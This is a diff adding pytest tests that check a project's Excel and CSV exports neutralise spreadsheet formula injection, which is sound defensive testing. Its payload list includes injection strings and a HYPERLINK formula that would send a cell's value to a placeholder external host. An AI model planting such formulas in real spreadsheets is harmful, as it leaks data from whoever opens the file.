@@ -3,6 +3,7 @@ import shutil
 import sys
 
 import pandas as pd
+import pytest
 from openpyxl import load_workbook
 
 sys.path.insert(0, str(Path(__file__).resolve().parents[2] / "scripts"))
@@ -113,3 +114,68 @@ def test_plot_image_export_skips_missing_paths_without_crashing():
     folder = export_plot_images(temp_dir, {"Missing Chart": str(temp_dir / "missing.png")}, "20260609_120000")
     assert folder.exists()
     assert (folder / "image_export_warnings.txt").exists()
+
+
+# ------------------------------------------------ formula injection (SD-03)
+HOSTILE = ["=1+1", '=HYPERLINK("http://example.invalid/?x="&A2,"USD")', "+1+1", "-2+3", "@SUM(1+1)", "\t=1+1", "\r=1+1", "\n=1+1", "＝1+1"]
+
+
+def hostile_tables():
+    metrics = pd.DataFrame({"Ticker": HOSTILE, "Total Return": [-0.05 * i for i in range(len(HOSTILE))], "Observations": range(len(HOSTILE)), "Data Completeness": "Complete", "Currency": HOSTILE[::-1]})
+    corr = pd.DataFrame([[1.0, -0.25], [-0.25, 1.0]], index=["=2+2", "AAPL"], columns=["=2+2", "AAPL"])
+    regressions = pd.DataFrame({"Y Ticker": ["=3+3"], "X Ticker": ["@X"], "beta": [-1.5], "observations": [30], "note": ["=4+4"]})
+    index = pd.to_datetime(["2024-01-02", "2024-01-03"])
+    prices = pd.DataFrame({"=2+2": [100.123456789012, 99.5], "AAPL": [float("nan"), 1e-7]}, index=index)
+    returns = pd.DataFrame({"=2+2": [-0.0062263, 0.5], "AAPL": [0.1, -0.1]}, index=index)
+    return metrics, corr, regressions, prices, returns
+
+
+def test_text_columns_really_have_the_new_pandas_dtype():
+    """The guard looked for dtype object, which pandas 3 no longer gives to text columns."""
+    assert hostile_tables()[0]["Currency"].dtype != object
+
+
+def test_no_text_becomes_a_formula_in_the_workbook_and_numbers_are_unchanged(tmp_path):
+    metrics, corr, regressions, prices, returns = hostile_tables()
+    settings = {"tickers": [{"ticker": "=5+5"}], "benchmark": "=6+6", "risk_free_rate": 0.04}
+    path = export_results_to_excel(str(tmp_path / "x.xlsx"), metrics, corr, regressions, ["=7+7"], prices=prices, returns=returns, settings=settings)
+    book = load_workbook(path)
+    cells = [c for sheet in book for row in sheet.iter_rows() for c in row if c.value is not None]
+    assert [c.coordinate for c in cells if c.data_type == "f"] == [], "no formula cell anywhere"
+    assert [c.value for c in cells if isinstance(c.value, str) and c.value[:1] in "=+-@\t\r\n＝"] == []
+    sheet = book["Dashboard Metrics"]
+    assert all(str(sheet.cell(r, 5).value).startswith("'") for r in range(2, 2 + len(HOSTILE)))
+    assert [sheet.cell(r, 2).value for r in range(2, 2 + len(HOSTILE))] == pytest.approx(metrics["Total Return"].tolist(), rel=1e-14)
+    assert all(sheet.cell(r, 2).data_type == "n" for r in range(2, 2 + len(HOSTILE))), "negative numbers stay numbers"
+    assert book["Correlation Matrix"]["A2"].value == "'=2+2" and book["Correlation Matrix"]["B1"].value == "'=2+2" and book["Correlation Matrix"]["C2"].value == -0.25
+    assert book["Regression Results"]["C2"].value == -1.5 and book["Regression Results"]["E2"].value == "'=4+4"
+    assert book["Prices"]["B2"].value == 100.123456789012 and book["Prices"]["A2"].value.date().isoformat() == "2024-01-02" and book["Prices"]["C2"].value is None
+
+
+def test_no_text_becomes_a_formula_in_the_csv_files_and_they_read_back(tmp_path):
+    import csv
+    metrics, corr, regressions, prices, returns = hostile_tables()
+    folder = Path(export_results_to_csv_folder(str(tmp_path / "csv"), metrics, corr, regressions, ["=7+7"], prices=prices, returns=returns, settings={"benchmark": "=6+6"}))
+    seen = 0
+    for file in folder.glob("*.csv"):
+        with file.open(newline="", encoding="utf-8") as handle:
+            for row in csv.reader(handle):
+                for cell in row:
+                    seen += 1
+                    if cell[:1] in ("=", "+", "-", "@", "\t", "\r", "\n", "＝"):
+                        float(cell)  # only a real number may begin with a sign
+    assert seen > 60
+    with (folder / "dashboard_metrics.csv").open(newline="", encoding="utf-8") as handle:
+        rows = list(csv.DictReader(handle))
+    assert [r["Ticker"] for r in rows] == ["'" + h for h in HOSTILE] and [float(r["Total Return"]) for r in rows] == metrics["Total Return"].tolist()
+    with (folder / "prices.csv").open(newline="", encoding="utf-8") as handle:
+        rows = list(csv.reader(handle))
+    assert rows[0] == ["Date", "'=2+2", "AAPL"] and rows[1] == ["2024-01-02", "100.123456789012", ""] and float(rows[2][2]) == 1e-7
+
+
+def test_ordinary_tables_are_exported_unchanged():
+    from exports import _safe_frame
+    metrics, corr, regressions, _warnings = sample_outputs()
+    for frame in (metrics, corr, regressions):
+        pd.testing.assert_frame_equal(_safe_frame(frame), frame)
+    assert _safe_frame(None).empty
